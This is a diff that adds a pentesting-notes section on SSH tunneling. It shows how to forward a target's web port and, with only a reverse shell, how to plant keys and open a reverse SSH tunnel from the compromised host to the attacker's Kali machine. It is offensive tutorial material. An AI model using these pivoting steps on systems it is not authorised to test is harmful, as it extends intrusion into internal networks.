@@ -35,3 +35,41 @@ Linux:
 
 ![image](https://user-images.githubusercontent.com/70958837/227789472-100101f6-f845-4126-8b65-275792605975.png)
 
+
+# SSH Single Port Tunneling
+
+Single port tunneling is a very useful tool if you don't have direct access to the system you are trying to exploit, but if you have a middle-man type system such as a foothold on a firewall. With these methods we can create a tunnel to send traffic from a specific port, such as web back to a external host, such as an attacker.
+
+If you have SSH access to the target, then this is very easy, just use the following command with the following rules:
+
+0.0.0.0:_OPENPORT_:_TARGET_:_FORWARDEDPORT_
+
+```ssh -N -L 0.0.0.0:9090:10.0.1.0:80 user@10.0.1.0```
+
+With this you can forward web traffic from the target, allowing exploits to be run
+
+IF you only have a reverse shell on the target this gets a tad bit more complicated
+
+1) Once you have your reverse shell foothold, you will wan to create a basic burner account on your local system, with a home directory and a password. This account is going to be accessible from the target, via SSH Key, so it is very important this user is completely unprivileged. 
+
+2) Now with the following command we can generate SSH Keys without an interactive prompt:
+
+Make a new directory for the keys to be made, on the target system, with the name of the burner user for ease of remeberance
+
+Now run the following:
+
+```ssh-keygen -N "" -C _USERNAME_ -f _UNSERNAME_```
+
+Maker sure the USERNAME matches the burner account you made
+
+3) Now switch to the burner user on Kali, and from their home directory make a folder called ".ssh"
+
+4) In here make a new file called 'authorized_keys' and paste the public key content from the target in this file.
+
+5) Now with the following command from the target, via your reverse shell you can achieve the same results as above without SSH access.
+
+```ssh -o StrictHostKeyChecking=no -T -R 9090:localhost:80 USERNAME@10.0.1.0 -i USERNAME
+
+Again use the same username as the user you created here and fill the first port number with the new port your using, and the second with the port you are forwarding.
+
+Now you have access to the target via the tunnel, and you can access the content.
